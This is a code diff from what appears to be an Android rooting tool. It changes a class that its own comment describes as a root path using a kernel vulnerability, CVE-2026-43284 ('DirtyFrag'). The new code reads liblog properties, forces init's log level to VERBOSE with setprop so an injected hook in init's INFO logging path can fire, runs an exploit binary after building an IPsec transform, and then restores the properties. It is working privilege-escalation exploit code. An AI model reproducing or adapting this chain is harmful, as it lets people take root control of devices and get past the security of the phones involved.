@@ -18,7 +18,9 @@ import java.nio.file.Files;
 import java.nio.file.StandardCopyOption;
 import java.security.SecureRandom;
 import java.util.ArrayList;
+import java.util.LinkedHashMap;
 import java.util.List;
+import java.util.Map;
 
 /**
  * The fallback root path: DFRoot (CVE-2026-43284, DirtyFrag), for a firmware
@@ -110,35 +112,16 @@ final class DfRoot {
                 + ", android " + Build.VERSION.RELEASE + ", patch "
                 + Build.VERSION.SECURITY_PATCH + "\n");
 
-        // The hook runs inside init's LOG path: at SILENT level liblog returns
-        // before the libc++ stream is built, so the hook never fires. Print
-        // what the device holds, try to lift log.tag, and stop only when init
-        // would still be silent afterwards.
-        String logTag = getprop(shell, "log.tag");
-        String persistLogTag = getprop(shell, "persist.log.tag");
-        String initLogTag = getprop(shell, "log.tag.init");
-        String persistLogSize = getprop(shell, "persist.logd.size");
-        log.line("[i] log properties: log.tag=" + show(logTag)
-                + ", persist.log.tag=" + show(persistLogTag)
-                + ", log.tag.init=" + show(initLogTag)
-                + ", persist.logd.size=" + show(persistLogSize) + "\n");
-        shell.run("setprop log.tag VERBOSE 2>&1", 15_000L);
-        String lifted = getprop(shell, "log.tag");
-        if ("VERBOSE".equals(lifted)) {
-            log.line("[i] log.tag set to VERBOSE\n");
-        } else {
-            log.line("[!] setprop log.tag VERBOSE refused (log.tag="
-                    + show(lifted) + ")\n");
-        }
-        String effective = !initLogTag.isEmpty() ? initLogTag
-                : !lifted.isEmpty() ? lifted
-                : !logTag.isEmpty() ? logTag
-                : persistLogTag;
-        if (silent(effective)) {
-            log.line("[!] log level is " + show(effective) + " (SILENT), so init's "
-                    + "LOG path cannot reach the hook. Change Developer options > "
-                    + "Logger buffer sizes, then run again.\n");
-            return 2;
+        // The hook fires from init's LOG(INFO) when it reaps the orphan, and
+        // libbase asks liblog before it builds the libc++ stream. liblog reads
+        // persist.log.tag.init, log.tag.init, persist.log.tag and then log.tag.
+        // So persist.log.tag=WARN hides INFO even after log.tag=VERBOSE. Print
+        // what the device holds, and lift the level just before the hook runs.
+        logLogProperties(shell, log);
+        String effective = effectiveInitLevel(shell);
+        if (blocksInfo(effective)) {
+            log.line("[i] init's INFO log is filtered (" + show(effective)
+                    + "); the hook needs it; lifting before the run\n");
         }
 
         // DirtyFrag stages ksud from the manager, and on Samsung that is
@@ -186,7 +169,15 @@ final class DfRoot {
                     .setEncryption(new IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, key))
                     .setIpv4Encapsulation(encap, senderPort)
                     .buildTransportModeTransform(loopback, spi);
-            return runBinary(bin, log, encap.getPort(), spi.getSpi(), key, senderPort);
+            Map<String, String> changed = new LinkedHashMap<>();
+            try {
+                if (!liftInitLogLevel(shell, changed, log)) {
+                    return 2;
+                }
+                return runBinary(bin, log, encap.getPort(), spi.getSpi(), key, senderPort);
+            } finally {
+                restoreProps(shell, changed, log);
+            }
         } finally {
             if (transform != null) transform.close();
             if (spi != null) spi.close();
@@ -347,10 +338,93 @@ final class DfRoot {
         return "";
     }
 
-    /** True for S/SILENT, the level where init's LOG macros do nothing. */
-    private static boolean silent(String level) {
-        return level != null && !level.isEmpty()
-                && Character.toUpperCase(level.charAt(0)) == 'S';
+    private static void logLogProperties(Shell shell, Log log) {
+        String persistInit = getprop(shell, "persist.log.tag.init");
+        String initTag = getprop(shell, "log.tag.init");
+        String persistTag = getprop(shell, "persist.log.tag");
+        String logTag = getprop(shell, "log.tag");
+        String persistLogSize = getprop(shell, "persist.logd.size");
+        log.line("[i] log properties: persist.log.tag.init=" + show(persistInit)
+                + ", log.tag.init=" + show(initTag)
+                + ", persist.log.tag=" + show(persistTag)
+                + ", log.tag=" + show(logTag)
+                + ", persist.logd.size=" + show(persistLogSize) + "\n");
+    }
+
+    /** The level liblog picks for tag "init", in its own property order. */
+    private static String effectiveInitLevel(Shell shell) {
+        return firstLevel(
+                getprop(shell, "persist.log.tag.init"),
+                getprop(shell, "log.tag.init"),
+                getprop(shell, "persist.log.tag"),
+                getprop(shell, "log.tag"));
+    }
+
+    private static String firstLevel(String... values) {
+        for (String value : values) {
+            if (value != null && !value.isEmpty()) {
+                return value;
+            }
+        }
+        return "";
+    }
+
+    /** True for W/E/F/A/S: levels that hide INFO before libbase builds the stream. */
+    private static boolean blocksInfo(String level) {
+        if (level == null || level.isEmpty()) {
+            return false;
+        }
+        char c = Character.toUpperCase(level.charAt(0));
+        return c == 'W' || c == 'E' || c == 'F' || c == 'A' || c == 'S';
+    }
+
+    /**
+     * Sets a property liblog reads for init until its INFO log passes, and
+     * records every changed value so the caller can put it back after the run.
+     */
+    private static boolean liftInitLogLevel(Shell shell, Map<String, String> changed, Log log) {
+        String[] keys = {
+                "log.tag.init", "log.tag", "persist.log.tag", "persist.log.tag.init",
+        };
+        for (String key : keys) {
+            if (!blocksInfo(effectiveInitLevel(shell))) {
+                break;
+            }
+            String before = getprop(shell, key);
+            if ("VERBOSE".equals(before)) {
+                continue;
+            }
+            shell.run("setprop " + key + " VERBOSE 2>&1", 15_000L);
+            String after = getprop(shell, key);
+            if ("VERBOSE".equals(after)) {
+                changed.putIfAbsent(key, before);
+                log.line("[i] set " + key + " to VERBOSE\n");
+            } else {
+                log.line("[!] setprop " + key + " VERBOSE refused (now "
+                        + show(after) + ")\n");
+            }
+        }
+        String effective = effectiveInitLevel(shell);
+        if (!blocksInfo(effective)) {
+            return true;
+        }
+        log.line("[!] init's INFO log is still filtered by " + show(effective)
+                + ", so the hook cannot fire. Change Developer options > Logger buffer sizes, "
+                + "then run again.\n");
+        return false;
+    }
+
+    private static void restoreProps(Shell shell, Map<String, String> changed, Log log) {
+        for (Map.Entry<String, String> entry : changed.entrySet()) {
+            String value = entry.getValue() == null ? "" : entry.getValue();
+            shell.run("setprop " + entry.getKey() + " "
+                    + ShizukuBridge.shellQuote(value) + " 2>&1", 15_000L);
+            String now = getprop(shell, entry.getKey());
+            if (!now.equals(value)) {
+                log.line("[!] could not restore " + entry.getKey() + " to "
+                        + show(value) + " (now " + show(now) + ")\n");
+            }
+        }
     }
 
     private static String show(String value) {
